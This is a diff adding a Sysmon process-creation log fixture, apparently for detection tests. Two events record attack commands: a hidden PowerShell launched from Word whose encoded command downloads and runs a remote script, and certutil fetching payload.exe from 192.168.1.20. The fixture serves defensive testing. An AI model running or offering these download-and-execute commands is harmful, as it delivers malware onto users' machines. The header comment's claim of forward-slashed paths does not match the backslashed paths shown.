@@ -1,0 +1,44 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!-- Trimmed Sysmon EventID 1 (process creation) export used by docs and tests.
+     Paths are forward-slashed so the file stays readable; Windows accepts both. -->
+<Events>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <EventID>1</EventID>
+      <Computer>ws-042</Computer>
+    </System>
+    <EventData>
+      <Data Name="UtcTime">2026-12-01 08:12:44.123</Data>
+      <Data Name="User">CORP\jdoe</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+      <Data Name="CommandLine">powershell.exe -NoP -NonI -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADEALgAyADAALwBwACcAKQAgAA==</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <EventID>1</EventID>
+      <Computer>ws-042</Computer>
+    </System>
+    <EventData>
+      <Data Name="UtcTime">2026-12-01 10:02:03.000</Data>
+      <Data Name="User">CORP\jdoe</Data>
+      <Data Name="Image">C:\Windows\System32\certutil.exe</Data>
+      <Data Name="ParentImage">C:\Program Files\Google\Chrome\Application\chrome.exe</Data>
+      <Data Name="CommandLine">certutil.exe -urlcache -split -f http://192.168.1.20/payload.exe %TEMP%\payload.exe</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <EventID>1</EventID>
+      <Computer>ws-042</Computer>
+    </System>
+    <EventData>
+      <Data Name="UtcTime">2026-12-01 09:00:00.000</Data>
+      <Data Name="User">CORP\svc-patch</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="ParentImage">C:\Windows\System32\services.exe</Data>
+      <Data Name="CommandLine">powershell.exe -NoProfile -File C:\PATCH\patch.ps1 -Severity Critical</Data>
+    </EventData>
+  </Event>
+</Events>
